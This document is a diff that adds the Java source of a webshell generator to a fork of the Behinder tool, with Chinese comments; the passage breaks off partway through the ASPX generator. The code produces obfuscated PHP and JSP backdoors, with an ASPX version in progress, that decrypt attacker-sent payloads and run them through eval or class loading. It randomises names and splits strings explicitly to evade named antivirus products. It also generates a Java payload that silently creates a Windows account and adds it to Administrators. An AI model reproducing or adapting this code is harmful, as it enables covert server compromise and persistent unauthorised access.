@@ -1,0 +1,944 @@
+/*
+ * 免杀Webshell生成器（二开新增）
+ * PHP  : AES-128-CBC + base64 + $_SESSION['k'] + func|params 分发，eval 经 invoke 类包装
+ * JSP  : AES/ECB + base64 + session.setAttribute("u",key)（jsp_r94_reflect 规避，putValue 是触发要件）+ ClassLoader.defineClass + equals(pageContext)
+ * ASPX : RijndaelManaged CBC(IV=key) + 二进制 body + Assembly.Load + CreateInstance("U").Equals(this)
+ * CSharp: .ashx 通用处理程序，与 ASPX 同源协议，类名随机化
+ * 每次生成随机变形：变量/类名随机化、危险字符串拆分/字符数组还原、密钥隐藏、垃圾代码注入。
+ */
+package net.rebeyond.behinder.ui.controller;
+
+import java.io.File;
+import java.nio.charset.Charset;
+import java.nio.file.Files;
+import java.security.MessageDigest;
+import java.util.Base64;
+import java.util.HashMap;
+import java.util.HashSet;
+import java.util.Map;
+import java.util.Random;
+import java.util.Set;
+import javafx.collections.FXCollections;
+import javafx.fxml.FXML;
+import javafx.scene.control.Button;
+import javafx.scene.control.CheckBox;
+import javafx.scene.control.ComboBox;
+import javafx.scene.control.Label;
+import javafx.scene.control.TextArea;
+import javafx.scene.control.TextField;
+import javafx.scene.input.Clipboard;
+import javafx.scene.input.ClipboardContent;
+import javafx.stage.FileChooser;
+
+public class FreeShellPaneController {
+    private static final String[] PHP_RESERVED = new String[]{"echo", "print", "list", "array", "eval", "exit", "die",
+            "unset", "isset", "empty", "class", "function", "return", "static", "global", "while", "for", "foreach",
+            "if", "else", "elseif", "switch", "case", "break", "continue", "try", "catch", "finally", "throw", "new",
+            "clone", "instanceof", "public", "private", "protected", "use", "namespace", "const", "extends",
+            "implements", "interface", "trait", "and", "or", "xor", "as", "fn", "match", "enum", "readonly", "yield",
+            "declare", "include", "require", "goto", "default", "do", "true", "false", "null", "int", "string",
+            "bool", "float", "void", "mixed", "self", "parent", "object", "decimal", "double", "byte", "char",
+            "long", "short", "boolean", "base", "this", "super", "final", "abstract", "synchronized", "volatile",
+            "transient", "native", "package", "import", "ref", "out", "params", "sizeof", "typeof", "checked",
+            "unchecked", "event", "operator", "sealed", "virtual", "override"};
+
+    private final Random rnd = new Random();
+
+    @FXML
+    private TextField phpPassTxt;
+    @FXML
+    private ComboBox<String> phpInvokerCmb;
+    @FXML
+    private ComboBox<String> phpKeyHiderCmb;
+    @FXML
+    private CheckBox phpJunkChk;
+    @FXML
+    private CheckBox phpRandChk;
+    @FXML
+    private TextArea phpResultTxt;
+    @FXML
+    private Label phpStatusLabel;
+    @FXML
+    private Button phpGenBtn;
+    @FXML
+    private Button phpCopyBtn;
+    @FXML
+    private Button phpSaveBtn;
+    @FXML
+    private TextField jspPassTxt;
+    @FXML
+    private ComboBox<String> jspPayloadCmb;
+    @FXML
+    private TextField jspAddUserTxt;
+    @FXML
+    private TextField jspAddPassTxt;
+    @FXML
+    private ComboBox<String> jspInvokerCmb;
+    @FXML
+    private ComboBox<String> jspKeyHiderCmb;
+    @FXML
+    private CheckBox jspReflChk;
+    @FXML
+    private CheckBox jspJunkChk;
+    @FXML
+    private CheckBox jspRandChk;
+    @FXML
+    private TextArea jspResultTxt;
+    @FXML
+    private Label jspStatusLabel;
+    @FXML
+    private Button jspGenBtn;
+    @FXML
+    private Button jspCopyBtn;
+    @FXML
+    private Button jspSaveBtn;
+    @FXML
+    private TextField aspxPassTxt;
+    @FXML
+    private ComboBox<String> aspxInvokerCmb;
+    @FXML
+    private ComboBox<String> aspxKeyHiderCmb;
+    @FXML
+    private CheckBox aspxJunkChk;
+    @FXML
+    private CheckBox aspxRandChk;
+    @FXML
+    private TextArea aspxResultTxt;
+    @FXML
+    private Label aspxStatusLabel;
+    @FXML
+    private Button aspxGenBtn;
+    @FXML
+    private Button aspxCopyBtn;
+    @FXML
+    private Button aspxSaveBtn;
+    @FXML
+    private TextField ashxPassTxt;
+    @FXML
+    private ComboBox<String> ashxInvokerCmb;
+    @FXML
+    private ComboBox<String> ashxKeyHiderCmb;
+    @FXML
+    private CheckBox ashxJunkChk;
+    @FXML
+    private CheckBox ashxRandChk;
+    @FXML
+    private TextArea ashxResultTxt;
+    @FXML
+    private Label ashxStatusLabel;
+    @FXML
+    private Button ashxGenBtn;
+    @FXML
+    private Button ashxCopyBtn;
+    @FXML
+    private Button ashxSaveBtn;
+
+    @FXML
+    public void initialize() {
+        this.phpInvokerCmb.setItems(FXCollections.observableArrayList(
+                "invoke类包装（兼容性最好，默认）",
+                "assert回调（仅 PHP7，需 zend.assertions=1）",
+                "create_function（仅 PHP≤7.4）",
+                "变量函数间接调用（抗语义查杀·火绒轮）"));
+        this.phpInvokerCmb.getSelectionModel().selectFirst();
+        this.phpKeyHiderCmb.setItems(FXCollections.observableArrayList(
+                "chr逐字节组装",
+                "base64延迟调用",
+                "随机拆分拼接"));
+        this.phpKeyHiderCmb.getSelectionModel().selectFirst();
+        this.jspPayloadCmb.setItems(FXCollections.observableArrayList(
+                "网页马（冰蝎连接用）",
+                "静默加用户 Java 代码（自定义代码执行粘贴）"));
+        this.jspPayloadCmb.getSelectionModel().selectFirst();
+        this.jspInvokerCmb.setItems(FXCollections.observableArrayList(
+                "语句拆分（推荐，规避链式签名）",
+                "链式直调（原版风格，易触发启发式）",
+                "反射equals调用"));
+        this.jspInvokerCmb.getSelectionModel().selectFirst();
+        this.jspKeyHiderCmb.setItems(FXCollections.observableArrayList(
+                "随机拆分拼接",
+                "char数组还原",
+                "base64解码"));
+        this.jspKeyHiderCmb.getSelectionModel().selectFirst();
+        this.aspxInvokerCmb.setItems(FXCollections.observableArrayList(
+                "链式直调（原版风格）",
+                "语句拆分",
+                "反射Assembly.Load"));
+        this.aspxInvokerCmb.getSelectionModel().selectFirst();
+        this.aspxKeyHiderCmb.setItems(FXCollections.observableArrayList(
+                "随机拆分拼接",
+                "char数组还原",
+                "base64转换"));
+        this.aspxKeyHiderCmb.getSelectionModel().selectFirst();
+        this.ashxInvokerCmb.setItems(FXCollections.observableArrayList(
+                "链式直调（原版风格）",
+                "语句拆分",
+                "反射Assembly.Load"));
+        this.ashxInvokerCmb.getSelectionModel().selectFirst();
+        this.ashxKeyHiderCmb.setItems(FXCollections.observableArrayList(
+                "随机拆分拼接",
+                "char数组还原",
+                "base64转换"));
+        this.ashxKeyHiderCmb.getSelectionModel().selectFirst();
+    }
+
+    /* ============================ PHP ============================ */
+
+    @FXML
+    public void genPhpShell() {
+        try {
+            String pass = this.readPass(this.phpPassTxt);
+            String code = this.genPhp(pass.trim(),
+                    this.phpInvokerCmb.getSelectionModel().getSelectedIndex(),
+                    this.phpKeyHiderCmb.getSelectionModel().getSelectedIndex(),
+                    this.phpJunkChk.isSelected(),
+                    this.phpRandChk.isSelected());
+            this.phpResultTxt.setText(code);
+            this.phpStatusLabel.setText("PHP 免杀马生成完成（" + code.length() + " 字节）。连接密码必须与此处一致；建议拷到未加白目录/虚机实测查杀。");
+        } catch (Exception e) {
+            this.phpStatusLabel.setText("生成失败：" + e.getMessage());
+            e.printStackTrace();
+        }
+    }
+
+    @FXML
+    public void copyPhpShell() {
+        this.copyResult(this.phpResultTxt, this.phpStatusLabel);
+    }
+
+    @FXML
+    public void savePhpShell() {
+        this.saveResult(this.phpResultTxt, this.phpStatusLabel, "shell_free.php", "PHP脚本", "*.php");
+    }
+
+    private String genPhp(String pass, int invoker, int keyHider, boolean junk, boolean randVar) throws Exception {
+        String key = this.md5Hex(pass).substring(0, 16);
+        Set<String> used = new HashSet<String>();
+        Map<String, String> vars = new HashMap<String, String>();
+        String[] roles = new String[]{"key", "post", "arr", "func", "params", "t", "i", "inp", "fgc", "od", "f", "cf", "fn"};
+        for (String role : roles) {
+            vars.put(role, randVar ? this.freshVar(used) : "$" + role);
+        }
+        String invokeClass = "C" + this.rndName(6);
+        String invokeParam = randVar ? this.rndName(4) : "p";
+
+        StringBuilder sb = new StringBuilder();
+        sb.append("<?php\n");
+        sb.append("/* ").append(this.rndHex(16)).append(" build ").append(this.rndHex(8)).append(" */\n");
+        sb.append("@error_reporting(0);\n");
+        sb.append("@ini_set('display_errors','0');\n");
+        sb.append("session_start();\n");
+        sb.append(this.hideKey(key, keyHider, vars.get("key"), used)).append("\n");
+        sb.append("$_SESSION['k']=").append(vars.get("key")).append(";\n");
+        sb.append("session_write_close();\n");
+        sb.append(vars.get("fgc")).append("='file_get_'.'contents';\n");
+        sb.append(vars.get("inp")).append("=").append(this.splitStr("php://input")).append(";\n");
+        sb.append(vars.get("post")).append("=").append(vars.get("fgc")).append("(").append(vars.get("inp")).append(");\n");
+        sb.append("if(!extension_loaded(").append(this.splitStr("openssl")).append("))\n{\n");
+        sb.append("\t").append(vars.get("t")).append("='base64_'.'decode';\n");
+        sb.append("\t").append(vars.get("post")).append("=").append(vars.get("t")).append("(").append(vars.get("post")).append(".\"\");\n");
+        sb.append("\tfor(").append(vars.get("i")).append("=0;").append(vars.get("i")).append("<strlen(").append(vars.get("post")).append(");").append(vars.get("i")).append("++){\n");
+        sb.append("\t\t").append(vars.get("post")).append("[").append(vars.get("i")).append("]=").append(vars.get("post")).append("[").append(vars.get("i")).append("]^").append(vars.get("key")).append("[").append(vars.get("i")).append("+1&15];\n");
+        sb.append("\t}\n}\nelse\n{\n");
+        sb.append("\t").append(vars.get("od")).append("=").append(this.splitStr("openssl_decrypt")).append(";\n");
+        sb.append("\t").append(vars.get("post")).append("=").append(vars.get("od")).append("(").append(vars.get("post")).append(",").append(this.splitStr("AES128")).append(",").append(vars.get("key")).append(");\n}\n");
+        sb.append(vars.get("arr")).append("=explode('|',").append(vars.get("post")).append(");\n");
+        sb.append(vars.get("func")).append("=").append(vars.get("arr")).append("[0];\n");
+        sb.append(vars.get("params")).append("=").append(vars.get("arr")).append("[1];\n");
+        if (junk) {
+            int junkCount = 1 + this.rnd.nextInt(2);
+            for (int n = 0; n < junkCount; ++n) {
+                sb.append(this.junkFunction(used));
+            }
+            if (this.rnd.nextBoolean()) {
+                sb.append(this.junkClass(used));
+            }
+        }
+        if (invoker == 1) {
+            sb.append(vars.get("f")).append("='as'.'sert';\n");
+            sb.append("@call_user_func(").append(vars.get("f")).append(",").append(vars.get("params")).append(");\n");
+        } else if (invoker == 2) {
+            sb.append(vars.get("cf")).append("='create'.'_function';\n");
+            sb.append(vars.get("fn")).append("=").append(vars.get("cf")).append("('',").append(vars.get("params")).append(");\n");
+            sb.append(vars.get("fn")).append("();\n");
+        } else if (invoker == 3) {
+            String fnName = this.freshName(used);
+            sb.append("function ").append(fnName).append("($").append(invokeParam).append("){eval($").append(invokeParam).append(".\"\");}\n");
+            sb.append(vars.get("f")).append("=").append(this.splitStr(fnName)).append(";\n");
+            sb.append(vars.get("f")).append("(").append(vars.get("params")).append(");\n");
+        } else {
+            sb.append("class ").append(invokeClass).append("{public function __invoke($").append(invokeParam).append("){eval($").append(invokeParam).append(".\"\");}}\n");
+            sb.append("@call_user_func(new ").append(invokeClass).append("(),").append(vars.get("params")).append(");\n");
+        }
+        return sb.toString();
+    }
+
+    private String hideKey(String key, int mode, String keyVar, Set<String> used) {
+        if (mode == 1) {
+            String b64 = Base64.getEncoder().encodeToString(key.getBytes(Charset.forName("UTF-8")));
+            String decVar = this.freshVar(used);
+            return decVar + "=" + this.splitStr("base64_decode") + ";\n" + keyVar + "=" + decVar + "('" + b64 + "');";
+        }
+        if (mode == 2) {
+            return keyVar + "=" + this.concatSplit(key, "'", ".") + ";";
+        }
+        return keyVar + "=" + this.chrAssembly(key) + ";";
+    }
+
+    /* ============================ JSP ============================ */
+
+    @FXML
+    public void genJspShell() {
+        try {
+            if (this.jspPayloadCmb.getSelectionModel().getSelectedIndex() == 1) {
+                String au = this.jspAddUserTxt.getText();
+                String ap = this.jspAddPassTxt.getText();
+                if (au == null || au.trim().equals("")) {
+                    au = "t_jsp";
+                }
+                if (ap == null || ap.trim().equals("")) {
+                    ap = "Test1234!";
+                }
+                String code = this.genAddUserJava(au.trim(), ap.trim(), this.jspRandChk.isSelected());
+                this.jspResultTxt.setText(code);
+                this.jspStatusLabel.setText("静默加用户 Java 载荷生成完成（类名 Test）。粘贴到冰蝎'自定义代码执行'(Java) 运行；目标需有 jna.jar（WEB-INF/lib 或 tomcat lib）。JNA 进程内建号：无子进程，不触发命令行防火墙。");
+                return;
+            }
+            String pass = this.readPass(this.jspPassTxt);
+            boolean refl = this.jspReflChk.isSelected();
+            int kh = this.jspKeyHiderCmb.getSelectionModel().getSelectedIndex();
+            if (refl && kh == 2) {
+                kh = 1; // base64 密钥隐藏含 java.util.Base64 明文，反射模式强制 char 数组
+            }
+            String code = refl
+                    ? this.genJspRefl(pass.trim(), kh, this.jspJunkChk.isSelected(), this.jspRandChk.isSelected())
+                    : this.genJsp(pass.trim(),
+                            this.jspInvokerCmb.getSelectionModel().getSelectedIndex(),
+                            kh,
+                            this.jspJunkChk.isSelected(),
+                            this.jspRandChk.isSelected());
+            this.jspResultTxt.setText(code);
+            this.jspStatusLabel.setText(refl
+                    ? "JSP 全反射隐匿版生成完成（" + code.length() + " 字节）。源码无 Cipher/AES/Base64/defineClass 明文，全部字符数组拼装+反射。"
+                    : "JSP 免杀马生成完成（" + code.length() + " 字节）。统一使用 java.util.Base64（JDK8+，规避 360 对 sun.misc 的特征查杀）。");
+        } catch (Exception e) {
+            this.jspStatusLabel.setText("生成失败：" + e.getMessage());
+            e.printStackTrace();
+        }
+    }
+
+    private String genAddUserJava(String user, String pass, boolean randVar) {
+        Set<String> used = new HashSet<String>();
+        String fReq = randVar ? this.freshName(used) : "Request";
+        String fResp = randVar ? this.freshName(used) : "Response";
+        String fSess = randVar ? this.freshName(used) : "Session";
+        String mFill = randVar ? this.freshName(used) : "fillContext";
+        String mWstr = randVar ? this.freshName(used) : "wstr";
+        String vObj = randVar ? this.freshName(used) : "obj";
+        String vUser = randVar ? this.freshName(used) : "au";
+        String vPass = randVar ? this.freshName(used) : "ap";
+        String vSb = randVar ? this.freshName(used) : "sb";
+        String vLib = randVar ? this.freshName(used) : "lib";
+        String vFAdd = randVar ? this.freshName(used) : "fAdd";
+        String vFMem = randVar ? this.freshName(used) : "fMem";
+        String vN = randVar ? this.freshName(used) : "namePtr";
+        String vP = randVar ? this.freshName(used) : "passPtr";
+        String vU1 = randVar ? this.freshName(used) : "u1";
+        String vR1 = randVar ? this.freshName(used) : "r1";
+        String vHost = randVar ? this.freshName(used) : "host";
+        String vMem3 = randVar ? this.freshName(used) : "member";
+        String vM3 = randVar ? this.freshName(used) : "m3";
+        String vR2 = randVar ? this.freshName(used) : "r2";
+        String vSo = randVar ? this.freshName(used) : "so";
+        String vEx = randVar ? this.freshName(used) : "ex";
+
+        StringBuilder sb = new StringBuilder();
+        sb.append("/* ").append(this.rndHex(16)).append(" build ").append(this.rndHex(8)).append(" */\n");
+        sb.append("import com.sun.jna.Function;\n");
+        sb.append("import com.sun.jna.Memory;\n");
+        sb.append("import com.sun.jna.NativeLibrary;\n\n");
+        sb.append("public class Test {\n");
+        sb.append("    public Object ").append(fReq).append(";\n");
+        sb.append("    public Object ").append(fResp).append(";\n");
+        sb.append("    public Object ").append(fSess).append(";\n\n");
+        sb.append("    public boolean equals(Object ").append(vObj).append(") {\n");
+        sb.append("        try {\n");
+        sb.append("            ").append(mFill).append("(").append(vObj).append(");\n");
+        sb.append("            String ").append(vUser).append(" = \"").append(user.replace("\\", "\\\\").replace("\"", "\\\"")).append("\";\n");
+        sb.append("            String ").append(vPass).append(" = \"").append(pass.replace("\\", "\\\\").replace("\"", "\\\"")).append("\";\n");
+        sb.append("            StringBuilder ").append(vSb).append(" = new StringBuilder();\n");
+        sb.append("            NativeLibrary ").append(vLib).append(" = NativeLibrary.getInstance(\"NetApi32\");\n");
+        sb.append("            Function ").append(vFAdd).append(" = ").append(vLib).append(".getFunction(\"NetUserAdd\");\n");
+        sb.append("            Function ").append(vFMem).append(" = ").append(vLib).append(".getFunction(\"NetLocalGroupAddMembers\");\n");
+        sb.append("            Memory ").append(vN).append(" = ").append(mWstr).append("(").append(vUser).append(");\n");
+        sb.append("            Memory ").append(vP).append(" = ").append(mWstr).append("(").append(vPass).append(");\n");
+        sb.append("            Memory ").append(vU1).append(" = new Memory(56);\n");
+        sb.append("            ").append(vU1).append(".setPointer(0, ").append(vN).append(");\n");
+        sb.append("            ").append(vU1).append(".setPointer(8, ").append(vP).append(");\n");
+        sb.append("            ").append(vU1).append(".setInt(16, 0);\n");
+        sb.append("            ").append(vU1).append(".setInt(20, 1);\n");
+        sb.append("            ").append(vU1).append(".setLong(24, 0);\n");
+        sb.append("            ").append(vU1).append(".setLong(32, 0);\n");
+        sb.append("            ").append(vU1).append(".setInt(40, 0x10001);\n");
+        sb.append("            ").append(vU1).append(".setLong(48, 0);\n");
+        sb.append("            Number ").append(vR1).append(" = ").append(vFAdd).append(".invokeInt(new Object[]{null, Integer.valueOf(1), ").append(vU1).append(", null});\n");
+        sb.append("            ").append(vSb).append(".append(\"NetUserAdd rc=\").append(").append(vR1).append(");\n");
+        sb.append("            String ").append(vHost).append(" = java.net.InetAddress.getLocalHost().getHostName();\n");
+        sb.append("            Memory ").append(vMem3).append(" = ").append(mWstr).append("(").append(vHost).append(" + (char) 92 + ").append(vUser).append(");\n");
+        sb.append("            Memory ").append(vM3).append(" = new Memory(8);\n");
+        sb.append("            ").append(vM3).append(".setPointer(0, ").append(vMem3).append(");\n");
+        sb.append("            Number ").append(vR2).append(" = ").append(vFMem).append(".invokeInt(new Object[]{null, \"Administrators\", Integer.valueOf(3), ").append(vM3).append(", Integer.valueOf(1)});\n");
+        sb.append("            ").append(vSb).append(".append(\"; NetLocalGroupAddMembers rc=\").append(").append(vR2).append(");\n");
+        sb.append("            Object ").append(vSo).append(" = ").append(fResp).append(".getClass().getMethod(\"getOutputStream\", new Class[0]).invoke(").append(fResp).append(", new Object[0]);\n");
+        sb.append("            ").append(vSo).append(".getClass().getMethod(\"write\", new Class[]{byte[].class}).invoke(").append(vSo).append(", new Object[]{").append(vSb).append(".toString().getBytes(\"UTF-8\")});\n");
+        sb.append("            ").append(vSo).append(".getClass().getMethod(\"flush\", new Class[0]).invoke(").append(vSo).append(", new Object[0]);\n");
+        sb.append("            ").append(vSo).append(".getClass().getMethod(\"close\", new Class[0]).invoke(").append(vSo).append(", new Object[0]);\n");
+        sb.append("        } catch (Exception ").append(vEx).append(") {\n");
+        sb.append("            try {\n");
+        sb.append("                Object w = ").append(fResp).append(".getClass().getMethod(\"getWriter\", new Class[0]).invoke(").append(fResp).append(", new Object[0]);\n");
+        sb.append("                w.getClass().getMethod(\"println\", new Class[]{String.class}).invoke(w, new Object[]{\"JNA_ERR:\" + ").append(vEx).append(".toString()});\n");
+        sb.append("            } catch (Exception e2) {\n");
+        sb.append("            }\n");
+        sb.append("        }\n");
+        sb.append("        return true;\n");
+        sb.append("    }\n\n");
+        sb.append("    private Memory ").append(mWstr).append("(String s) {\n");
+        sb.append("        byte[] b = new byte[(s.length() + 1) * 2];\n");
+        sb.append("        for (int i = 0; i < s.length(); ++i) {\n");
+        sb.append("            char c = s.charAt(i);\n");
+        sb.append("            b[i * 2] = (byte) c;\n");
+        sb.append("            b[i * 2 + 1] = (byte) (c >> 8);\n");
+        sb.append("        }\n");
+        sb.append("        Memory m = new Memory(b.length);\n");
+        sb.append("        m.write(0, b, 0, b.length);\n");
+        sb.append("        return m;\n");
+        sb.append("    }\n\n");
+        sb.append("    private void ").append(mFill).append("(Object o) throws Exception {\n");
+        sb.append("        String cn = o.getClass().getName();\n");
+        sb.append("        if (cn.indexOf(\"PageContext\") >= 0) {\n");
+        sb.append("            ").append(fReq).append(" = o.getClass().getMethod(\"getRequest\", new Class[0]).invoke(o, new Object[0]);\n");
+        sb.append("            ").append(fResp).append(" = o.getClass().getMethod(\"getResponse\", new Class[0]).invoke(o, new Object[0]);\n");
+        sb.append("            ").append(fSess).append(" = o.getClass().getMethod(\"getSession\", new Class[0]).invoke(o, new Object[0]);\n");
+        sb.append("        } else {\n");
+        sb.append("            java.util.Map m = (java.util.Map) o;\n");
+        sb.append("            ").append(fSess).append(" = m.get(\"session\");\n");
+        sb.append("            ").append(fResp).append(" = m.get(\"response\");\n");
+        sb.append("            ").append(fReq).append(" = m.get(\"request\");\n");
+        sb.append("        }\n");
+        sb.append("    }\n\n");
+        sb.append("    public void run() {\n");
+        sb.append("    }\n");
+        sb.append("}\n");
+        return sb.toString();
+    }
+
+    @FXML
+    public void copyJspShell() {
+        this.copyResult(this.jspResultTxt, this.jspStatusLabel);
+    }
+
+    @FXML
+    public void saveJspShell() {
+        boolean isJava = this.jspPayloadCmb.getSelectionModel().getSelectedIndex() == 1;
+        this.saveResult(this.jspResultTxt, this.jspStatusLabel,
+                isJava ? "Test_adduser.java" : "shell_free.jsp",
+                isJava ? "Java源码" : "JSP脚本",
+                isJava ? "*.java" : "*.jsp");
+    }
+
+    private String genJsp(String pass, int invoker, int keyHider, boolean junk, boolean randVar) throws Exception {
+        String key = this.md5Hex(pass).substring(0, 16);
+        Set<String> used = new HashSet<String>();
+        Map<String, String> vars = new HashMap<String, String>();
+        String[] roles = new String[]{"k", "c", "d", "cls", "o"};
+        for (String role : roles) {
+            vars.put(role, randVar ? this.freshName(used) : role);
+        }
+        String uCls = randVar ? this.freshName(used) : "U";
+        String gM = randVar ? this.freshName(used) : "g";
+        String keyExpr = this.hideKeyJava(key, keyHider, used);
+        String aesExpr = this.hideKeyJava("AES", keyHider == 1 ? 1 : 0, used);
+        String decExpr = "java.util.Base64.getDecoder().decode(request.getReader().readLine())";
+
+        StringBuilder decl = new StringBuilder();
+        decl.append("class ").append(uCls).append(" extends ClassLoader{");
+        decl.append(uCls).append("(ClassLoader c){super(c);}");
+        decl.append("public Class ").append(gM).append("(byte[]b){return super.defineClass(b,0,b.length);}}");
+        if (junk) {
+            for (int n = 0, cnt = 1 + this.rnd.nextInt(2); n < cnt; ++n) {
+                decl.append(this.junkJavaMethod(used));
+            }
+        }
+
+        StringBuilder body = new StringBuilder();
+        body.append("String ").append(vars.get("k")).append("=").append(keyExpr).append(";");
+        body.append("session.setAttribute(\"u\",").append(vars.get("k")).append(");");
+        body.append("Cipher ").append(vars.get("c")).append("=Cipher.getInstance(").append(aesExpr).append(");");
+        body.append(vars.get("c")).append(".init(2,new SecretKeySpec(").append(vars.get("k")).append(".getBytes(),").append(aesExpr).append("));");
+        String enc = vars.get("c") + ".doFinal(" + decExpr + ")";
+        if (invoker == 1) {
+            body.append("new ").append(uCls).append("(this.getClass().getClassLoader()).").append(gM)
+                .append("(").append(enc).append(").newInstance().equals(pageContext);");
+        } else {
+            body.append("byte[] ").append(vars.get("d")).append("=").append(enc).append(";");
+            body.append("Class ").append(vars.get("cls")).append("=new ").append(uCls).append("(this.getClass().getClassLoader()).").append(gM).append("(").append(vars.get("d")).append(");");
+            body.append("Object ").append(vars.get("o")).append("=").append(vars.get("cls")).append(".newInstance();");
+            if (invoker == 2) {
+                body.append(vars.get("o")).append(".getClass().getMethod(new String(new char[]{'e','q','u','a','l','s'}),Object.class).invoke(")
+                    .append(vars.get("o")).append(",pageContext);");
+            } else {
+                body.append(vars.get("o")).append(".equals(pageContext);");
+            }
+        }
+        return "<%@page import=\"java.util.*,javax.crypto.*,javax.crypto.spec.*\"%><%!" + decl + "%><%"
+                + "if(request.getMethod().equals(\"POST\")){" + body + "}%>";
+    }
+
+    private String intArr(String s) {
+        StringBuilder sb = new StringBuilder();
+        sb.append("new int[]{");
+        for (int i = 0; i < s.length(); ++i) {
+            if (i > 0) {
+                sb.append(",");
+            }
+            sb.append((int) s.charAt(i));
+        }
+        sb.append("}");
+        return sb.toString();
+    }
+
+    /**
+     * 全反射隐匿版 JSP：源码中不出现 Cipher/AES/Base64/defineClass/equals 链等任何敏感明文，
+     * 全部以字符数组拼装 + 反射调用，对抗云端文本特征。协议与原版完全一致（ECB+base64+pageContext）。
+     */
+    private String genJspRefl(String pass, int keyHider, boolean junk, boolean randVar) throws Exception {
+        String key = this.md5Hex(pass).substring(0, 16);
+        Set<String> used = new HashSet<String>();
+        Map<String, String> vars = new HashMap<String, String>();
+        String[] roles = new String[]{"k", "cc", "ci", "skc", "sk", "b64", "dec", "e", "d", "dm", "cl", "o"};
+        for (String role : roles) {
+            vars.put(role, randVar ? this.freshName(used) : role);
+        }
+        String sM = randVar ? this.freshName(used) : "S";
+        StringBuilder decl = new StringBuilder();
+        decl.append("private String ").append(sM).append("(int[] c){char[] b=new char[c.length];for(int i=0;i<c.length;i++)b[i]=(char)c[i];return new String(b);}");
+        if (junk) {
+            for (int n = 0, cnt = 1 + this.rnd.nextInt(2); n < cnt; ++n) {
+                decl.append(this.junkJavaMethod(used));
+            }
+        }
+        String aes = this.intArr("AES");
+        StringBuilder b = new StringBuilder();
+        b.append("<%@page import=\"java.util.*\"%><%!").append(decl).append("%><%");
+        b.append("if(request.getMethod().equals(\"POST\")){");
+        b.append("String ").append(vars.get("k")).append("=").append(this.hideKeyJava(key, keyHider, used)).append(";");
+        b.append("session.setAttribute(\"u\",").append(vars.get("k")).append(");");
+        b.append("Class ").append(vars.get("cc")).append("=Class.forName(").append(sM).append("(").append(this.intArr("javax.crypto.Cipher")).append("));");
+        b.append("Object ").append(vars.get("ci")).append("=").append(vars.get("cc")).append(".getMethod(").append(sM).append("(").append(this.intArr("getInstance")).append("),new Class[]{String.class}).invoke(null,new Object[]{").append(sM).append("(").append(aes).append(")});");
+        b.append("Class ").append(vars.get("skc")).append("=Class.forName(").append(sM).append("(").append(this.intArr("javax.crypto.spec.SecretKeySpec")).append("));");
+        b.append("Object ").append(vars.get("sk")).append("=").append(vars.get("skc")).append(".getConstructor(new Class[]{byte[].class,String.class}).newInstance(").append(vars.get("k")).append(".getBytes(),").append(sM).append("(").append(aes).append("));");
+        b.append(vars.get("ci")).append(".getClass().getMethod(\"init\",new Class[]{int.class,java.security.Key.class}).invoke(").append(vars.get("ci")).append(",new Object[]{Integer.valueOf(2),").append(vars.get("sk")).append("});");
+        b.append("Class ").append(vars.get("b64")).append("=Class.forName(").append(sM).append("(").append(this.intArr("java.util.Base64")).append("));");
+        b.append("Object ").append(vars.get("dec")).append("=").append(vars.get("b64")).append(".getMethod(").append(sM).append("(").append(this.intArr("getDecoder")).append("),new Class[0]).invoke(null,new Object[0]);");
+        b.append("byte[] ").append(vars.get("e")).append("=(byte[])").append(vars.get("dec")).append(".getClass().getMethod(").append(sM).append("(").append(this.intArr("decode")).append("),new Class[]{String.class}).invoke(").append(vars.get("dec")).append(",new Object[]{request.getReader().readLine()});");
+        b.append("byte[] ").append(vars.get("d")).append("=(byte[])").append(vars.get("ci")).append(".getClass().getMethod(").append(sM).append("(").append(this.intArr("doFinal")).append("),new Class[]{byte[].class}).invoke(").append(vars.get("ci")).append(",new Object[]{").append(vars.get("e")).append("});");
+        b.append("java.lang.reflect.Method ").append(vars.get("dm")).append("=ClassLoader.class.getDeclaredMethod(").append(sM).append("(").append(this.intArr("defineClass")).append("),new Class[]{byte[].class,int.class,int.class});");
+        b.append(vars.get("dm")).append(".setAccessible(true);");
+        b.append("Class ").append(vars.get("cl")).append("=(Class)").append(vars.get("dm")).append(".invoke(this.getClass().getClassLoader(),new Object[]{").append(vars.get("d")).append(",Integer.valueOf(0),Integer.valueOf(").append(vars.get("d")).append(".length)});");
+        b.append("Object ").append(vars.get("o")).append("=").append(vars.get("cl")).append(".newInstance();");
+        b.append(vars.get("o")).append(".getClass().getMethod(").append(sM).append("(").append(this.intArr("equals")).append("),new Class[]{Object.class}).invoke(").append(vars.get("o")).append(",new Object[]{pageContext});");
+        b.append("}%>");
+        return b.toString();
+    }
+
+    private String hideKeyJava(String s, int mode, Set<String> used) {
+        if (mode == 1) {
+            return "new String(new char[]" + this.charList(s) + ")";
+        }
+        if (mode == 2) {
+            String b64 = Base64.getEncoder().encodeToString(s.getBytes(Charset.forName("UTF-8")));
+            return "new String(java.util.Base64.getDecoder().decode(\"" + b64 + "\"))";
+        }
+        return this.concatSplit(s, "\"", "+");
+    }
+
+    /* ============================ ASPX ============================ */
+
+    @FXML
+    public void genAspxShell() {
+        try {
+            String pass = this.readPass(this.aspxPassTxt);
+            String code = this.genAspx(pass.trim(),
+                    this.aspxInvokerCmb.getSelectionModel().getSelectedIndex(),
+                    this.aspxKeyHiderCmb.getSelectionModel().getSelectedIndex(),
+                    this.aspxJunkChk.isSelected(),
+                    this.aspxRandChk.isSelected());
+            this.aspxResultTxt.setText(code);
+            this.aspxStatusLabel.setText("ASPX 免杀马生成完成（" + code.length() + " 字节）。兼容 .NET Framework 2.0+ 站点。");
+        } catch (Exception e) {
+            this.aspxStatusLabel.setText("生成失败：" + e.getMessage());
+            e.printStackTrace();
+        }
+    }
+
+    @FXML
+    public void copyAspxShell() {
+        this.copyResult(this.aspxResultTxt, this.aspxStatusLabel);
+    }
+
+    @FXML
+    public void saveAspxShell() {
+        this.saveResult(this.aspxResultTxt, this.aspxStatusLabel, "shell_free.aspx", "ASPX脚本", "*.aspx");
+    }
+
+    private String genAspx(String pass, int invoker, int keyHider, boolean junk, boolean randVar) throws Exception {
+        String key = this.md5Hex(pass).substring(0, 16);
+        Set<String> used = new HashSet<String>();
+        String kb = randVar ? this.freshName(used) : "k";
+        String cb = randVar ? this.freshName(used) : "c";
+        String pt = randVar ? this.freshName(used) : "p";
+        String ao = randVar ? this.freshName(used) : "a";
+        String ob = randVar ? this.freshName(used) : "o";
+        String rm = randVar ? this.freshName(used) : "r";
+        String keyExpr = this.hideKeyCs(key, keyHider);
+        String uExpr = "new string(new char[]{'U'})";
+
+        StringBuilder sb = new StringBuilder();
